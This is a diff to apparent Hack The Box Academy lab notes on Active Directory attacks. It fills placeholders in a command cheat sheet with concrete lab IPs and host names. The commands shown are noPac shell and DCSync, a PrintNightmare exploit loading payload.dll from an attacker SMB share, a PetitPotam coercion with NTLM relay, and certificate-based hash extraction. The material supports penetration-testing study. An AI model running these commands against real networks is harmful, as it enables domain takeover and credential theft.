@@ -179,7 +179,7 @@ secretsdump.py -just-dc-user INLANEFREIGHT/administrator "ACADEMY-EA-DC01$"@172.
 ### Lab Question 2: "Apply what was taught to gain a shell on DC01. Submit the contents of flag.txt located in the DailyTasks directory on the Administrator's desktop."
 ```bash
 # 1. SSH to Attack Host
-ssh htb-student@<target-ip>
+ssh htb-student@172.16.5.25
 
 # 2. Scan and Exploit
 cd /opt/noPac
@@ -248,15 +248,15 @@ BLEEDING EDGE EXPLOITATION WORKFLOW
 
 | Goal | Command / Syntax |
 |---|---|
-| **NoPac Scan** | `sudo python3 scanner.py domain/user:pass -dc-ip <IP> -use-ldap` |
-| **NoPac Shell** | `sudo python3 noPac.py domain/user:pass -dc-ip <IP> -dc-host <DC> -shell --impersonate admin -use-ldap` |
+| **NoPac Scan** | `sudo python3 scanner.py domain/user:pass -dc-ip 172.16.5.25 -use-ldap` |
+| **NoPac Shell** | `sudo python3 noPac.py domain/user:pass -dc-ip 172.16.5.25 -dc-host ACADEMY-EA-DC01 -shell --impersonate admin -use-ldap` |
 | **NoPac DCSync** | `sudo python3 noPac.py ... -dump -just-dc-user domain/admin` |
-| **Print Spooler Check** | `rpcdump.py @<IP> \| egrep 'MS-RPRN\|MS-PAR'` |
-| **PrintNightmare Exec** | `sudo python3 CVE-2021-1675.py domain/user:pass@<IP> '\\<ATTACKER_IP>\Share\payload.dll'` |
+| **Print Spooler Check** | `rpcdump.py @172.16.5.25 \| egrep 'MS-RPRN\|MS-PAR'` |
+| **PrintNightmare Exec** | `sudo python3 CVE-2021-1675.py domain/user:pass@172.16.5.25 '\\172.16.5.200\Share\payload.dll'` |
 | **PetitPotam Relay** | `sudo ntlmrelayx.py -smb2support --target http://<CA>/certsrv/certfnsh.asp --adcs --template DomainController` |
-| **PetitPotam Coerce** | `python3 PetitPotam.py <ATTACKER_IP> <DC_IP>` |
+| **PetitPotam Coerce** | `python3 PetitPotam.py 172.16.5.200 172.16.5.5` |
 | **PKINIT TGT Request** | `python3 gettgtpkinit.py domain/DC$ -pfx-base64 <CERT> dc.ccache` |
-| **DCSync with Cert** | `export KRB5CCNAME=dc.ccache && secretsdump.py -k -no-pass "DC$"@<DC>` |
+| **DCSync with Cert** | `export KRB5CCNAME=dc.ccache && secretsdump.py -k -no-pass "DC$"@ACADEMY-EA-DC01` |
 | **Get NT Hash from Cert**| `python3 getnthash.py -key <AS-REP_KEY> domain/DC$` |
 
 ---
